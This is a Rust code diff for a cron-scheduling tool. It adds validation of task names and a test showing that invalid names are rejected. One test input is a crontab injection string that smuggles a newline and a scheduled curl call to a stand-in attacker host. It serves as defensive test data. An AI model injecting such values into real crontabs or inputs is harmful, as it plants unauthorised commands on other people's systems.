@@ -174,6 +174,16 @@ pub fn write_crontab(content: &str) -> Result<()> {
 }
 
 pub fn run_schedule_add(name: &str, cron: &str, args: &str) -> Result<()> {
+    if name.is_empty()
+        || !name
+            .chars()
+            .all(|c| c.is_ascii_alphanumeric() || c == '_' || c == '-')
+    {
+        return Err(anyhow!(
+            "Task name must be non-empty and contain only letters, digits, '_' or '-' (got '{}')",
+            name
+        ));
+    }
     let is_special = matches!(
         cron.trim(),
         "@reboot"
@@ -480,5 +490,23 @@ mod tests {
     fn test_format_cron_command_quotes_executable_path() {
         let line = format_cron_command("0 2 * * *", "/opt/my tools/dustoff", "clean -y");
         assert_eq!(line, "0 2 * * * '/opt/my tools/dustoff' clean -y");
+    }
+
+    #[test]
+    fn test_add_rejects_invalid_names() {
+        for bad in [
+            "",
+            "evil\n0 * * * * curl http://attacker",
+            "has space",
+            "semi;colon",
+            "pipe|name",
+        ] {
+            let err = run_schedule_add(bad, "0 2 * * *", "clean -y")
+                .expect_err("invalid name must be rejected");
+            assert!(
+                err.to_string().contains("Task name"),
+                "unexpected error for {bad:?}: {err}"
+            );
+        }
     }
 }
